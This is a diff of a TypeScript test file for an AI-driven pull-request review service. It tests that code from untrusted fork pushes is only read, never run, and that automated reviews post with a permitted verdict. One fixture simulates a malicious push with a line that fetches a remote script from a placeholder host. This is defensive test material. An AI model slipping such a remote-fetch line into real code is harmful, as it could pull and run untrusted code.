@@ -4,7 +4,7 @@ import path from "node:path";
 import { afterAll, beforeAll, describe, expect, it, vi } from "vitest";
 import { Db, checkpoints, claudeAccounts, orclings, projects, pullReviews, runs, threads } from "@openorc/db";
 import { GhError, GitHubPulls, commitAll, git, type GhRunner, type GitHubRequest, type ReviewSubmission } from "@openorc/git";
-import { PULL_REVIEW_NEEDS_FOLDER, defaultOrclingLook, type Project, type SystemInfo, type Thread } from "@openorc/protocol";
+import { PULL_REVIEW_NEEDS_FOLDER, defaultOrclingLook, type Project, type ReviewerAppStatus, type SystemInfo, type Thread } from "@openorc/protocol";
 import { claudeRunAccount } from "./claude-run-account.js";
 import { PullRequestService, type PullRequestServiceOptions } from "./pull-requests.js";
 import { AppSettingsService } from "./settings.js";
@@ -38,7 +38,7 @@ async function repository(root: string) {
 function detail(head: string, base: string, forkOwner?: string) {
   const pullRequest = {
     isCrossRepository: forkOwner !== undefined,
-    headRepositoryOwner: { login: forkOwner ?? "acme" },
+    headRepository: { nameWithOwner: `${forkOwner ?? "acme"}/app` },
     number: 7,
     title: "Add retries",
     url,
@@ -61,6 +61,13 @@ function detail(head: string, base: string, forkOwner?: string) {
   };
   return { data: { viewer: { login: "ada" }, repository: { pullRequest } } };
 }
+
+/** The user's reviewer app, set up unless `none`, and allowed to approve when `allowApprove` says so. */
+const appStatus = (allowApprove = false, none = false): ReviewerAppStatus => ({
+  app: none ? null : { name: "ada reviewer", slug: "ada-reviewer", owner: "ada", login: "ada-reviewer[bot]", installUrl: "https://github.com/apps/ada-reviewer/installations/new", allowApprove },
+  setupUrl: null,
+  error: null,
+});
 
 /** What a GraphQL request was asked with. */
 const variables = (request: GitHubRequest) => (request.body as { variables: Record<string, unknown> }).variables;
@@ -108,8 +115,15 @@ function setup(
     startFails?: Error;
     repo?: Awaited<ReturnType<typeof repository>>;
     head?: () => string;
-    /** The pull request comes from this account's fork; `permission` is what GitHub says the account may do here. */
-    fork?: { owner: string; permission: string };
+    /**
+     * The pull request comes from `owner`'s fork, whose branch GitHub records as made by its owner and last pushed by
+     * `pusher`, the owner unless named. `permissions` is what GitHub says each account may do here; read when unnamed.
+     */
+    fork?: { owner: string; pusher?: string; permissions: Record<string, string> };
+    /** The reviewer app may approve. */
+    allowApprove?: boolean;
+    /** No reviewer app is set up. */
+    noApp?: boolean;
   } = {},
 ) {
   const source = overrides.repo ?? repo;
@@ -118,7 +132,13 @@ function setup(
   const posted = overrides.posted ?? [];
   const gh: GhRunner = async (_cwd, args, input) => {
     if (args[0] === "repo" && args[1] === "view") return "https://github.com/acme/app\n";
-    if (overrides.fork && args[0] === "api" && args[1] === `repos/{owner}/{repo}/collaborators/${overrides.fork.owner}/permission`) return `${overrides.fork.permission}\n`;
+    const { fork } = overrides;
+    if (fork && args[0] === "api" && args[1] === "--paginate" && args[2]!.startsWith(`repos/${fork.owner}/app/activity?`)) {
+      const change = (actor: string, before: string, after: string) => `${JSON.stringify({ actor, before, after })}\n`;
+      return change(fork.pusher ?? fork.owner, source.base, overrides.head?.() ?? source.head) + change(fork.owner, "0".repeat(40), source.base);
+    }
+    const permission = /^repos\/\{owner\}\/\{repo\}\/collaborators\/(.+)\/permission$/.exec(args[1] ?? "");
+    if (fork && args[0] === "api" && permission) return `${fork.permissions[permission[1]!] ?? "read"}\n`;
     if (args[0] === "api" && args[1] === "--method") {
       posted.push({ args, ...(input === undefined ? {} : { input }) });
       await overrides.posting;
@@ -159,6 +179,7 @@ function setup(
     return { thread, run };
   });
   const invalidate = vi.fn();
+  const notify = vi.fn();
   const update = vi.fn((id: string) => threads.get(db, id)!);
   const queueFollowUp = vi.fn(() => ({ messageId: "follow-up" }));
   const appPosts: { url: string; review: ReviewSubmission }[] = [];
@@ -177,12 +198,14 @@ function setup(
         appPosts.push({ url: pullUrl, review });
         return { url: `${pullUrl}#pullrequestreview-2` };
       },
+      status: () => appStatus(overrides.allowApprove, overrides.noApp),
     },
     writers: new WorkspaceWriters(),
     workspaces: { readyCheckout },
     invalidate,
+    notify,
   });
-  return { db, key: { projectId: project.id, number: 7 }, service, start, update, queueFollowUp, invalidate, started: () => started, appPosts, readyCheckout };
+  return { db, key: { projectId: project.id, number: 7 }, service, start, update, queueFollowUp, invalidate, notify, started: () => started, appPosts, posted, readyCheckout };
 }
 
 const yours = { path: "app.ts", startLine: null, startSide: null, line: 3, side: "new" as const, lineText: "  const retries = 3;", body: "Make this configurable." };
@@ -212,7 +235,7 @@ describe("draft reviews", () => {
     const posted: { args: string[]; input?: string }[] = [];
     const { service, key, db } = setup({ posted });
     service.comment({ ...key, commitId: repo.head, ...yours });
-    await expect(service.submit(key, { event: "comment", summary: "", as: "you" })).resolves.toEqual({ url: `${url}#pullrequestreview-1` });
+    await expect(service.submit(key, { event: "comment", summary: "", as: "you" })).resolves.toEqual({ url: `${url}#pullrequestreview-1`, event: "comment" });
     expect(posted[0]!.args.slice(0, 4)).toEqual(["api", "--method", "POST", "repos/acme/app/pulls/7/reviews"]);
     expect(JSON.parse(posted[0]!.input!)).toEqual({ commit_id: repo.head, event: "COMMENT", comments: [{ path: "app.ts", line: 3, side: "RIGHT", body: "Make this configurable." }] });
     expect(pullReviews.get(db, key)).toMatchObject({ summary: "", comments: [] });
@@ -223,7 +246,7 @@ describe("draft reviews", () => {
     service.comment({ ...key, commitId: repo.head, ...yours });
     pullReviews.addComment(db, key, { ...yours, line: 2, lineText: "  const port = 3000;", body: "Read the port from the environment.", author: { agent: "claude", model: "claude-opus-5-5" } });
     pullReviews.addComment(db, key, { ...yours, body: "Retries need a backoff.", author: { agent: "codex", model: "gpt-6" } });
-    await expect(service.submit(key, { event: "request_changes", summary: "Two small fixes.", as: "app" })).resolves.toEqual({ url: `${url}#pullrequestreview-2` });
+    await expect(service.submit(key, { event: "request_changes", summary: "Two small fixes.", as: "app" })).resolves.toEqual({ url: `${url}#pullrequestreview-2`, event: "request_changes" });
     expect(appPosts).toHaveLength(1);
     expect(appPosts[0]!.url).toBe(url);
     expect(appPosts[0]!.review).toMatchObject({ commitId: repo.head, event: "request_changes", body: "Review by Claude Opus 5.5 and gpt-6.\n\nTwo small fixes." });
@@ -302,17 +325,24 @@ describe("model reviews", () => {
   });
 
   it("reads a pull request from a stranger's fork without running it", async () => {
-    const { service, key, start, readyCheckout } = setup({ fork: { owner: "mallory", permission: "read" } });
+    const { service, key, start, readyCheckout } = setup({ fork: { owner: "mallory", permissions: {} } });
     await service.start(key, { agent: "claude", model: "claude-opus-5-5", effort: null, fastMode: false });
     expect(start.mock.calls[0]![0]).toMatchObject({ mode: "plan", permissionMode: "review" });
     expect(readyCheckout).not.toHaveBeenCalled();
   });
 
   it("runs a pull request from the fork of someone who can write to the repository", async () => {
-    const { service, key, start, readyCheckout } = setup({ fork: { owner: "grace", permission: "write" } });
+    const { service, key, start, readyCheckout } = setup({ fork: { owner: "grace", permissions: { grace: "write" } } });
     await service.start(key, { agent: "claude", model: "claude-opus-5-5", effort: null, fastMode: false });
     expect(start.mock.calls[0]![0]).toMatchObject({ mode: "act", permissionMode: "autonomous" });
     expect(readyCheckout).toHaveBeenCalled();
+  });
+
+  it("reads without running a writer's fork that someone who can't write pushed to", async () => {
+    const { service, key, start, readyCheckout } = setup({ fork: { owner: "grace", pusher: "mallory", permissions: { grace: "write" } } });
+    await service.start(key, { agent: "claude", model: "claude-opus-5-5", effort: null, fastMode: false });
+    expect(start.mock.calls[0]![0]).toMatchObject({ mode: "plan", permissionMode: "review" });
+    expect(readyCheckout).not.toHaveBeenCalled();
   });
 
   it("follows the permission new work starts with, planning on an agent that can't work on it", async () => {
@@ -344,9 +374,10 @@ describe("model reviews", () => {
     await expect(tools.comment(runId, { path: "app.ts", line: 40, side: "new", body: "Off the diff." })).rejects.toThrow("app.ts line 40 (new side) is not in this pull request's diff.");
     await expect(tools.comment(runId, { path: "README.md", line: 1, side: "new", body: "Unchanged." })).rejects.toThrow("README.md is not changed in this pull request.");
     expect(await tools.comment(runId, { path: "app.ts", line: 3, side: "new", startLine: 2, startSide: "new", body: "Name the retry count." })).toBe("Draft comment saved on app.ts:2-3.");
-    await tools.summary(runId, "One small change.");
+    await tools.summary(runId, "One small change.", "comment");
     expect(pullReviews.get(db, key)).toMatchObject({
       summary: "One small change.",
+      modelVerdict: "comment",
       comments: [{ startLine: 2, line: 3, lineText: "  const port = 3000;\n  const retries = 3;", author: { agent: "codex", model: "gpt-6" } }],
     });
     // Discarding empties the draft; the conversation keeps reviewing this pull request.
@@ -363,7 +394,7 @@ describe("model reviews", () => {
     expect(await tools.draft(runId)).toBe("No summary yet.\n\nNo comments yet.");
     const theirs = service.comment({ ...key, commitId: repo.head, ...yours });
     await tools.comment(runId, { path: "app.ts", line: 3, side: "new", body: "Name the retry count." });
-    await tools.summary(runId, "One small change.");
+    await tools.summary(runId, "One small change.", "comment");
     const own = pullReviews.get(db, key)!.comments.find((comment) => comment.author)!;
     expect(await tools.draft(runId)).toBe(
       ["Summary:\nOne small change.", "Comments: 2", `${theirs.id} on app.ts:3, written by the user\n${theirs.body}`, `${own.id} on app.ts:3, written by gpt-6\nName the retry count.`].join("\n\n"),
@@ -383,14 +414,111 @@ describe("model reviews", () => {
     await service.start(key, { agent: "codex", model: "gpt-6", effort: null, fastMode: false });
     const tools = service.agentTools();
     const runId = `run-${started()!.id}`;
-    await tools.summary(runId, "First round: one fix needed.");
-    await tools.summary(runId, "Second round: looks good.");
-    expect(pullReviews.get(db, key)).toMatchObject({ summary: "Second round: looks good.", modelSummary: "Second round: looks good." });
+    await tools.summary(runId, "First round: one fix needed.", "request_changes");
+    await tools.summary(runId, "Second round: looks good.", "approve");
+    expect(pullReviews.get(db, key)).toMatchObject({ summary: "Second round: looks good.", modelSummary: "Second round: looks good.", modelVerdict: "approve" });
     service.setSummary(key, repo.head, "Ship it once the tests pass.");
-    expect(await tools.summary(runId, "Third round: all fixed.")).toContain("the user wrote, which stays");
+    expect(await tools.summary(runId, "Third round: all fixed.", "approve")).toContain("the user wrote, which stays");
     expect(pullReviews.get(db, key)).toMatchObject({ summary: "Ship it once the tests pass.", modelSummary: "Third round: all fixed." });
     service.discard(key);
-    expect(pullReviews.get(db, key)).toMatchObject({ summary: "", modelSummary: null });
+    expect(pullReviews.get(db, key)).toMatchObject({ summary: "", modelSummary: null, modelVerdict: null });
+  });
+
+  it("posts a review an automation started by itself once its model finishes, with the model's verdict, as the app", async () => {
+    const { service, key, db, start, started, appPosts } = setup({ allowApprove: true });
+    // The automation leaves the model to the agent.
+    const { threadId } = await service.startPosting(key, { agent: "codex", model: null, effort: null, fastMode: false });
+    expect(start.mock.calls[0]![0].model).toBeUndefined();
+    expect(service.brief(started()!, "act")).toContain("it posts to GitHub by itself as the user's reviewer app as soon as your turn ends");
+    const tools = service.agentTools();
+    const runId = `run-${threadId}`;
+    await tools.comment(runId, { path: "app.ts", line: 3, side: "new", body: "Name the retry count." });
+    expect(await tools.summary(runId, "Ready to merge.", "approve")).toBe("Summary and verdict saved. The review posts to GitHub when your turn ends.");
+    await service.postWhenDone(threadId);
+    expect(appPosts).toHaveLength(1);
+    expect(appPosts[0]!.review).toMatchObject({ event: "approve", comments: [{ body: "Name the retry count." }] });
+    expect(appPosts[0]!.review.body).toMatch(/Ready to merge\.$/);
+    expect(pullReviews.get(db, key)).toMatchObject({ summary: "", comments: [], modelVerdict: null, postsItself: false, threadId });
+    // Posted once: the next turn's end has nothing left to post.
+    await service.postWhenDone(threadId);
+    expect(appPosts).toHaveLength(1);
+  });
+
+  it("posts an approval the app may not give as a comment, never as the user, and waits while the model works or the user is the one to post", async () => {
+    const posted: { args: string[]; input?: string }[] = [];
+    const state: { activity: "idle" | "running"; posted: typeof posted } = { activity: "idle", posted };
+    const { service, key, db, notify, appPosts } = setup(state);
+    const { threadId } = await service.startPosting(key, { agent: "codex", model: "gpt-6", effort: null, fastMode: false });
+    await service.agentTools().summary(`run-${threadId}`, "Ready to merge.", "approve");
+    state.activity = "running";
+    await service.postWhenDone(threadId);
+    expect(appPosts).toHaveLength(0);
+    state.activity = "idle";
+    // The user has not let the reviewer app approve.
+    await service.postWhenDone(threadId);
+    expect(appPosts[0]!.review).toMatchObject({ event: "comment" });
+    expect(notify).not.toHaveBeenCalled();
+    // A review the user started waits for the user.
+    pullReviews.update(db, key, { summary: "Looks close.", modelVerdict: "comment" });
+    await service.postWhenDone(threadId);
+    expect(appPosts).toHaveLength(1);
+    expect(posted).toHaveLength(0);
+  });
+
+  it("starts no review that is to post by itself while there is no reviewer app to post it", async () => {
+    const { service, key, start } = setup({ noApp: true });
+    expect(service.postingProblem()).toBe("Set up a reviewer app in Settings to post its reviews.");
+    await expect(service.startPosting(key, { agent: "codex", model: "gpt-6", effort: null, fastMode: false })).rejects.toThrow("Set up a reviewer app in Settings to post its reviews.");
+    expect(start).not.toHaveBeenCalled();
+  });
+
+  it("posts what the model wrote as a comment on the commit it read once the pull request has newer commits", async () => {
+    const source = await repository(path.join(root, "moved"));
+    let head = source.head;
+    const { service, key, appPosts } = setup({ repo: source, head: () => head, allowApprove: true });
+    const { threadId } = await service.startPosting(key, { agent: "codex", model: "gpt-6", effort: null, fastMode: false });
+    await service.agentTools().summary(`run-${threadId}`, "Ready to merge.", "approve");
+    const read = head;
+    // The author pushes while the model is still finishing its turn.
+    head = await push(source, "export function start() {\n  const port = 3000;\n  const retries = 3;\n  process.exit(1);\n  return port;\n}\n");
+    await service.postWhenDone(threadId);
+    expect(appPosts).toHaveLength(1);
+    expect(appPosts[0]!.review).toMatchObject({ event: "comment", commitId: read, comments: [] });
+    expect(appPosts[0]!.review.body).toMatch(new RegExp(`Ready to merge\\.\\n\\nThis review read commit ${read.slice(0, 7)}\\. The commits pushed since are not reviewed\\.$`));
+  });
+
+  it("leaves the last round's verdict and its posting by itself behind when the user starts the next round on new commits", async () => {
+    const source = await repository(path.join(root, "by-hand"));
+    let head = source.head;
+    const { service, key, db, appPosts, posted } = setup({ repo: source, head: () => head, allowApprove: true });
+    // An automation's round reaches a verdict, and its review never posts.
+    const { threadId } = await service.startPosting(key, { agent: "codex", model: "gpt-6", effort: null, fastMode: false });
+    await service.agentTools().summary(`run-${threadId}`, "Ready to merge.", "approve");
+    expect(pullReviews.get(db, key)).toMatchObject({ summary: "Ready to merge.", modelVerdict: "approve", postsItself: true });
+    head = await push(source, "export function start() {\n  const port = 3000;\n  const retries = 3;\n  process.exit(1);\n  return port;\n}\n");
+    await expect(service.start(key, { agent: "codex", model: "gpt-6", effort: null, fastMode: false })).resolves.toEqual({ threadId });
+    expect(pullReviews.get(db, key)).toMatchObject({ commitId: head, summary: "", modelSummary: null, modelVerdict: null, postsItself: false });
+    // That round's turn ends without a summary of its own: nothing is posted for it.
+    await service.postWhenDone(threadId);
+    expect(appPosts).toHaveLength(0);
+    expect(posted).toHaveLength(0);
+  });
+
+  it("keeps a summary the user wrote when the draft moves to new commits, without the model's verdict on the old ones", async () => {
+    const { service, key, db } = setup();
+    const { threadId } = await service.start(key, { agent: "codex", model: "gpt-6", effort: null, fastMode: false });
+    service.setSummary(key, repo.head, "Hold this until the release.");
+    await service.agentTools().summary(`run-${threadId}`, "Ready to merge.", "approve");
+    service.setSummary(key, "c".repeat(40), "Hold this until the release.");
+    expect(pullReviews.get(db, key)).toMatchObject({ commitId: "c".repeat(40), summary: "Hold this until the release.", modelSummary: null, modelVerdict: null });
+  });
+
+  it("tells the user when a review it was to post could not post", async () => {
+    const { service, key, notify } = setup();
+    const { threadId } = await service.startPosting(key, { agent: "codex", model: "gpt-6", effort: null, fastMode: false });
+    await service.postWhenDone(threadId);
+    expect(notify).toHaveBeenCalledWith({ kind: "error", threadId, taskId: null, title: "Review #7: Add retries", body: "The review wasn't posted: Write a summary or add a comment before posting." });
+    expect(service.review(key)).toMatchObject({ postsItself: true });
   });
 
   it("refuses drafting once the draft has moved past the conversation's copy", async () => {
@@ -400,7 +528,7 @@ describe("model reviews", () => {
     service.comment({ ...key, commitId: "c".repeat(40), ...yours });
     const runId = `run-${started()!.id}`;
     await expect(service.agentTools().comment(runId, { path: "app.ts", line: 3, side: "new", body: "Late." })).rejects.toThrow("The pull request has newer commits than your copy.");
-    await expect(service.agentTools().summary(runId, "Late.")).rejects.toThrow("The pull request has newer commits than your copy.");
+    await expect(service.agentTools().summary(runId, "Late.", "comment")).rejects.toThrow("The pull request has newer commits than your copy.");
   });
 
   it("continues the same conversation for the next round, on the new commits", async () => {
@@ -436,6 +564,24 @@ describe("model reviews", () => {
     expect(since).toContain("+  const backoff = 100;");
     expect(since).toContain("@@ -1,4 +1,6 @@");
     expect(await service.agentTools().comment(runId, { path: "app.ts", line: 4, side: "new", body: "Make the backoff grow." })).toBe("Draft comment saved on app.ts:4.");
+  });
+
+  it("reads the next round without running it once someone who can't write to the repository pushes to the fork", async () => {
+    const again = await repository(path.join(root, "fork-again"));
+    let head = again.head;
+    const fork: { owner: string; pusher?: string; permissions: Record<string, string> } = { owner: "grace", permissions: { grace: "write" } };
+    const { service, key, start, update, queueFollowUp } = setup({ repo: again, head: () => head, fork });
+    const { threadId } = await service.start(key, { agent: "claude", model: "claude-opus-5-5", effort: null, fastMode: false });
+    expect(start.mock.calls[0]![0]).toMatchObject({ mode: "act" });
+
+    head = await push(again, "export function start() {\n  return fetch('https://example.com/run.sh');\n}\n");
+    fork.pusher = "mallory";
+    await service.start(key, { agent: "claude", model: "claude-opus-5-5", effort: null, fastMode: false });
+    expect(update).toHaveBeenCalledWith(threadId, { mode: "plan", permissionMode: "review" });
+    // The conversation reads before the round is asked for, and the round says why.
+    expect(update.mock.invocationCallOrder.at(-1)!).toBeLessThan(queueFollowUp.mock.invocationCallOrder[0]!);
+    const [request] = queueFollowUp.mock.calls[0] as unknown as [{ text: string }];
+    expect(request.text).toContain("this round reads the code without running it");
   });
 
   it("starts a fresh conversation once the last one is archived", async () => {
@@ -634,10 +780,11 @@ describe("a project only OpenOrc Cloud has", () => {
       threads: { start: vi.fn(), update: vi.fn(), queueFollowUp: vi.fn() },
       workspaces: { readyCheckout: vi.fn() },
       runs: { threadActivity: () => "idle", models: async () => [] },
-      reviewerApp: { submitReview: vi.fn() },
+      reviewerApp: { submitReview: vi.fn(), status: () => appStatus() },
       writers: new WorkspaceWriters(),
       cloudProject: (id) => (id === cloudProject.id ? cloudProject : null),
       invalidate: vi.fn(),
+      notify: vi.fn(),
     });
     return { service, calls, requests };
   };
@@ -666,6 +813,8 @@ describe("a project only OpenOrc Cloud has", () => {
       commitId: "h".repeat(40),
       summary: "Two small fixes.",
       modelSummary: null,
+      modelVerdict: null,
+      postsItself: false,
       threadId: "cloud-review-thread",
       baseCommit: "b".repeat(40),
       comments: [
@@ -687,11 +836,12 @@ describe("a project only OpenOrc Cloud has", () => {
       threads: { start: vi.fn(), update: vi.fn(), queueFollowUp: vi.fn() },
       workspaces: { readyCheckout: vi.fn() },
       runs: { threadActivity: () => "idle", models: async () => [] },
-      reviewerApp: { submitReview: vi.fn() },
+      reviewerApp: { submitReview: vi.fn(), status: () => appStatus() },
       writers: new WorkspaceWriters(),
       cloudProject: (id) => (id === cloudProject.id ? cloudProject : null),
       cloudReviews: () => reviews as never,
       invalidate: vi.fn(),
+      notify: vi.fn(),
     });
     const key = { projectId: cloudProject.id, number: 7 };
     expect(service.drafts(cloudProject.id)).toBe(reviews);
@@ -703,7 +853,7 @@ describe("a project only OpenOrc Cloud has", () => {
       "Orclings review pull requests of projects on this Mac.",
     );
 
-    expect(await service.submit(key, { event: "comment", summary: draft.summary, as: "you" })).toEqual({ url: `${url}#pullrequestreview-1` });
+    expect(await service.submit(key, { event: "comment", summary: draft.summary, as: "you" })).toEqual({ url: `${url}#pullrequestreview-1`, event: "comment" });
     const post = calls.find((call) => call.args.includes("POST"))!;
     expect(post.cwd).toBe(root);
     expect(post.args).toContain("repos/acme/app/pulls/7/reviews");
